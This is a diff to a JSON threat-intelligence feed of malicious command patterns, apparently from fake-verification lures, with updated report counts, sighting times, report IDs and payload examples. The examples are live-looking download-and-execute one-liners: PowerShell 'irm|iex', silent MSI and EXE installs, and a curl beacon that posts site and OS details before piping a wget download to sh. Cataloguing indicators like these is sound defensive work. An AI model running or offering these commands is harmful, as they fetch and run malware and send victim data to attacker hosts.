@@ -475,10 +475,9 @@
     "Pattern": "irm '<URL>'|iex;",
     "DistinctPayloadCount": 55,
     "ReportCount": 55,
-    "FirstSeen": "2026-12-09T03:23:42.489000+00:00",
-    "LastSeen": "2026-12-16T00:36:26.070000+00:00",
+    "FirstSeen": "2026-12-09T06:05:45.620000+00:00",
+    "LastSeen": "2026-12-16T03:08:44.944000+00:00",
     "ReportIds": [
-      "cmxfkd33j01bn0omlqyiauz29",
       "cmxfq5hhu01ks0omlfa36gt0b",
       "cmxg3bp7q024o0omlox6k16vn",
       "cmxggjvgo05er0omleid614le",
@@ -532,7 +531,8 @@
       "cmxoci6ta16rn0oml765yvsr1",
       "cmxopieqy17920omll81ir14a",
       "cmxp2ffdt17tv0omll23fllo8",
-      "cmxpegxor003t0omlqg4yek2r"
+      "cmxpegxor003t0omlqg4yek2r",
+      "cmxpjwt8h00n00omlc81kkkya"
     ],
     "PayloadExamples": [
       "irm 'browser.older-codes.beer/043a98a9ce8b5861'|iex;",
@@ -548,6 +548,7 @@
       "irm 'browser.older-codes.beer/667191a0256ad161'|iex;",
       "irm 'browser.older-codes.beer/6c49a7ea135ee18b'|iex;",
       "irm 'browser.older-codes.beer/6c4d341defc52f2a'|iex;",
+      "irm 'browser.older-codes.beer/70e20245b0337806'|iex;",
       "irm 'browser.older-codes.beer/75d0b925eee02e80'|iex;",
       "irm 'browser.older-codes.beer/7635956e7994cf23'|iex;",
       "irm 'browser.older-codes.beer/86db0d480f04baa3'|iex;",
@@ -582,7 +583,6 @@
       "irm 'cloflare-codes.beer/6871ee4db8c43f75'|iex;",
       "irm 'cloflare-codes.beer/86f67f4476559a26'|iex;",
       "irm 'cloflare-codes.beer/909a3e5e73ae1be9'|iex;",
-      "irm 'cloflare-codes.beer/ac1692b11f08b680'|iex;",
       "irm 'cloflare-codes.beer/b9a90f8b04dcafc7'|iex;",
       "irm 'cloflare-codes.beer/c3e590a23e13fac9'|iex;",
       "irm 'cloflare-codes.beer/c4ae5e32790eac6a'|iex;",
@@ -595,9 +595,9 @@
   {
     "Pattern": "IRM <URL> | IEX",
     "DistinctPayloadCount": 6,
-    "ReportCount": 104,
+    "ReportCount": 105,
     "FirstSeen": "2026-12-09T16:05:30.569000+00:00",
-    "LastSeen": "2026-12-16T00:36:36.224000+00:00",
+    "LastSeen": "2026-12-16T03:07:42.533000+00:00",
     "ReportIds": [
       "cmxgbkrnc008c0omlcl6xyusd",
       "cmxggadu804w40omlzlpptnh5",
@@ -702,7 +702,8 @@
       "cmxnz8rsz14230oml1ujnohjt",
       "cmxo12n9h152o0omlysx5pkyh",
       "cmxoph4uf177q0omlxmootkb8",
-      "cmxpeh5f8005y0omlgftc0f1c"
+      "cmxpeh5f8005y0omlgftc0f1c",
+      "cmxpjvh1o00kc0omlired8f6i"
     ],
     "PayloadExamples": [
       "IRM gitlab[.]com/ImmOdest-56ZF6F/b53d418e-edd8-4ba0-8323-66c09d3634fe/-/raw/main/701-c6116c93b4f3 | IEX",
@@ -779,6 +780,25 @@
     ]
   },
   {
+    "Pattern": "curl -sL -d \"id=<UUID>&location=Europe%2FAmsterdam%20%7C%20en-US&siteUrl=<ENCODED_URL>&os=Linux%20x86_64&lastVisitAt=<TIMESTAMP>&lastShellAt=<TIMESTAMP>\" \"<URL>\" && wget -qO- '<URL>' -L | sh",
+    "DistinctPayloadCount": 4,
+    "ReportCount": 4,
+    "FirstSeen": "2026-12-09T06:04:24.422000+00:00",
+    "LastSeen": "2026-12-16T03:08:14.722000+00:00",
+    "ReportIds": [
+      "cmxfq3qu601fz0omllqu5csdr",
+      "cmxgpfca50a8e0oml9qybjrw3",
+      "cmxm6i8zh01ax0omlchen9zf4",
+      "cmxpjw5wj00lo0omlrljyo82m"
+    ],
+    "PayloadExamples": [
+      "curl -sL -d \"id=27f97c22-8101-4640-9dab-9f02cce5f98c&location=Europe%2FAmsterdam%20%7C%20en-US&siteUrl=https%3A%2F%2Fwww[.]justgorgeous[.]com[.]au%2F&os=Linux%20x86_64&lastVisitAt=2026-12-09T22%3A32%3A59.867Z&lastShellAt=2026-12-09T22%3A32%3A59.867Z\" \"https://script[.]google[.]com/macros/s/AKfycbzs0vQRvI-2Bx4VUUCxUA4k64HdkiHicTmuK3y1MXAl7AgjPIWtRBZqH0v6EzzeuBaH/exec\" && wget -qO- 'https://script-six-tawny[.]vercel[.]app/lin' -L | sh",
+      "curl -sL -d \"id=83f03091-e3ec-4cb4-b7f3-75d5992742c9&location=Europe%2FAmsterdam%20%7C%20en-US&siteUrl=https%3A%2F%2Faeonafrica.co.za%2F&os=Linux%20x86_64&lastVisitAt=2026-12-13T18%3A29%3A22.945Z&lastShellAt=2026-12-13T18%3A29%3A22.945Z\" \"https://script[.]google[.]com/macros/s/AKfycbzs0vQRvI-2Bx4VUUCxUA4k64HdkiHicTmuK3y1MXAl7AgjPIWtRBZqH0v6EzzeuBaH/exec\" && wget -qO- 'https://script-six-tawny[.]vercel[.]app/lin' -L | sh",
+      "curl -sL -d \"id=c8a7c524-6ed1-4812-9bf8-3a49d86447a0&location=Europe%2FAmsterdam%20%7C%20en-US&siteUrl=https%3A%2F%2Fwebperfology[.]kinsta[.]cloud%2F&os=Linux%20x86_64&lastVisitAt=2026-12-16T03%3A08%3A02.757Z&lastShellAt=2026-12-16T03%3A08%3A02.757Z\" \"https://script[.]google[.]com/macros/s/AKfycbzs0vQRvI-2Bx4VUUCxUA4k64HdkiHicTmuK3y1MXAl7AgjPIWtRBZqH0v6EzzeuBaH/exec\" && wget -qO- 'https://claude-flare-verification[.]vercel[.]app/lin' -L | sh",
+      "curl -sL -d \"id=f2ca797d-971a-4aa1-a097-eec40d9feb7e&location=Europe%2FAmsterdam%20%7C%20en-US&siteUrl=https%3A%2F%2Fwww[.]bosphorusmetal[.]com%2F&os=Linux%20x86_64&lastVisitAt=2026-12-09T06%3A04%3A12.149Z&lastShellAt=2026-12-09T06%3A04%3A12.149Z\" \"https://script[.]google[.]com/macros/s/AKfycbzs0vQRvI-2Bx4VUUCxUA4k64HdkiHicTmuK3y1MXAl7AgjPIWtRBZqH0v6EzzeuBaH/exec\" && wget -qO- 'https://script-six-tawny[.]vercel[.]app/lin' -L | sh"
+    ]
+  },
+  {
     "Pattern": "powershell -nop -c \"$fl=$env:TEMP+'\\mn.ps1'; powershell curl.exe -sk -o $fl '<URL>';powershell -ep bypass -File $fl\"",
     "DistinctPayloadCount": 4,
     "ReportCount": 4,
@@ -798,28 +818,11 @@
     ]
   },
   {
-    "Pattern": "curl -sL -d \"id=<UUID>&location=Europe%2FAmsterdam%20%7C%20en-US&siteUrl=<ENCODED_URL>&os=Linux%20x86_64&lastVisitAt=<TIMESTAMP>&lastShellAt=<TIMESTAMP>\" \"<URL>\" && wget -qO- '<URL>' -L | sh",
-    "DistinctPayloadCount": 3,
-    "ReportCount": 3,
-    "FirstSeen": "2026-12-09T06:04:24.422000+00:00",
-    "LastSeen": "2026-12-13T18:30:12.050000+00:00",
-    "ReportIds": [
-      "cmxfq3qu601fz0omllqu5csdr",
-      "cmxgpfca50a8e0oml9qybjrw3",
-      "cmxm6i8zh01ax0omlchen9zf4"
-    ],
-    "PayloadExamples": [
-      "curl -sL -d \"id=27f97c22-8101-4640-9dab-9f02cce5f98c&location=Europe%2FAmsterdam%20%7C%20en-US&siteUrl=https%3A%2F%2Fwww[.]justgorgeous[.]com[.]au%2F&os=Linux%20x86_64&lastVisitAt=2026-12-09T22%3A32%3A59.867Z&lastShellAt=2026-12-09T22%3A32%3A59.867Z\" \"https://script[.]google[.]com/macros/s/AKfycbzs0vQRvI-2Bx4VUUCxUA4k64HdkiHicTmuK3y1MXAl7AgjPIWtRBZqH0v6EzzeuBaH/exec\" && wget -qO- 'https://script-six-tawny[.]vercel[.]app/lin' -L | sh",
-      "curl -sL -d \"id=83f03091-e3ec-4cb4-b7f3-75d5992742c9&location=Europe%2FAmsterdam%20%7C%20en-US&siteUrl=https%3A%2F%2Faeonafrica.co.za%2F&os=Linux%20x86_64&lastVisitAt=2026-12-13T18%3A29%3A22.945Z&lastShellAt=2026-12-13T18%3A29%3A22.945Z\" \"https://script[.]google[.]com/macros/s/AKfycbzs0vQRvI-2Bx4VUUCxUA4k64HdkiHicTmuK3y1MXAl7AgjPIWtRBZqH0v6EzzeuBaH/exec\" && wget -qO- 'https://script-six-tawny[.]vercel[.]app/lin' -L | sh",
-      "curl -sL -d \"id=f2ca797d-971a-4aa1-a097-eec40d9feb7e&location=Europe%2FAmsterdam%20%7C%20en-US&siteUrl=https%3A%2F%2Fwww[.]bosphorusmetal[.]com%2F&os=Linux%20x86_64&lastVisitAt=2026-12-09T06%3A04%3A12.149Z&lastShellAt=2026-12-09T06%3A04%3A12.149Z\" \"https://script[.]google[.]com/macros/s/AKfycbzs0vQRvI-2Bx4VUUCxUA4k64HdkiHicTmuK3y1MXAl7AgjPIWtRBZqH0v6EzzeuBaH/exec\" && wget -qO- 'https://script-six-tawny[.]vercel[.]app/lin' -L | sh"
-    ]
-  },
-  {
     "Pattern": "$f=\"$env:TEMP\\$([guid]::NewGuid().ToString('N').Substring(0,10)).msi\";iwr \"<URL>\" -OutFile $f -UseBasicParsing;cmd /c msiexec /i $f /qn;exit",
     "DistinctPayloadCount": 2,
-    "ReportCount": 29,
+    "ReportCount": 32,
     "FirstSeen": "2026-12-09T17:23:52.232000+00:00",
-    "LastSeen": "2026-12-16T02:59:23.749000+00:00",
+    "LastSeen": "2026-12-16T03:12:54.256000+00:00",
     "ReportIds": [
       "cmxgedjhc03c70omlduo7clid",
       "cmxgw6lxv04400omlz0bn4amt",
@@ -849,7 +852,10 @@
       "cmxp1hikr17rm0omlt3z93gjd",
       "cmxp6olul18450omllxe23ryb",
       "cmxpfjg1h007j0omlfjlahvwi",
-      "cmxpjks6500g70omlqqcyi7a8"
+      "cmxpjks6500g70omlqqcyi7a8",
+      "cmxpjt33f00ha0oml1flrjur7",
+      "cmxpjt85q00io0omli1gg0wks",
+      "cmxpk25jv00tg0omlynie99j5"
     ],
     "PayloadExamples": [
       "$f=\"$env:TEMP\\$([guid]::NewGuid().ToString('N').Substring(0,10)).msi\";iwr \"https://1trues[.]com/x\" -OutFile $f -UseBasicParsing;cmd /c msiexec /i $f /qn;exit",
@@ -932,9 +938,9 @@
   {
     "Pattern": "iex(irm <URL>)",
     "DistinctPayloadCount": 1,
-    "ReportCount": 7,
+    "ReportCount": 8,
     "FirstSeen": "2026-12-15T17:26:23.546000+00:00",
-    "LastSeen": "2026-12-16T02:24:28.307000+00:00",
+    "LastSeen": "2026-12-16T03:10:51.456000+00:00",
     "ReportIds": [
       "cmxoz3w8h17lr0oml1f19bx0w",
       "cmxp01qrh17mp0oml68xntb5u",
@@ -942,7 +948,8 @@
       "cmxp1xp8u17sw0omlc9dakf86",
       "cmxp2gca517v60oml3iq8sm0u",
       "cmxpc4xbr00090oml3n5l5kpw",
-      "cmxpibvb400b10oml7k8rkkhh"
+      "cmxpibvb400b10oml7k8rkkhh",
+      "cmxpjzium00s60omlp7f2zehf"
     ],
     "PayloadExamples": [
       "iex(irm nersdeoyioyrpr[.]com/h)"
@@ -970,15 +977,16 @@
   {
     "Pattern": "$p=\"$env:APPDATA\\uni2\\Beautifull.exe\"; New-Item (Split-Path $p) -ItemType Directory -Force | Out-Null; curl.exe -fsL -o \"$p\" \"<URL>\"; if (Test-Path $p) { Start-Process $p }; exit",
     "DistinctPayloadCount": 1,
-    "ReportCount": 5,
+    "ReportCount": 6,
     "FirstSeen": "2026-12-10T09:22:28.114000+00:00",
-    "LastSeen": "2026-12-15T06:52:33.342000+00:00",
+    "LastSeen": "2026-12-16T03:07:52.076000+00:00",
     "ReportIds": [
       "cmxhcmb0h019x0oml1qy69j3q",
       "cmxhl2ira01ig0oml2ktr52aj",
       "cmxjq2lz506vk0omlgyng8jch",
       "cmxnz8fsx141k0omlwd0cauix",
-      "cmxocgrxs16nr0omly44d2iu2"
+      "cmxocgrxs16nr0omly44d2iu2",
+      "cmxpjvodr00l60omlkpv6d8c2"
     ],
     "PayloadExamples": [
       "$p=\"$env:APPDATA\\uni2\\Beautifull.exe\"; New-Item (Split-Path $p) -ItemType Directory -Force | Out-Null; curl.exe -fsL -o \"$p\" \"https://woodland-furniture[.]com\"; if (Test-Path $p) { Start-Process $p }; exit"
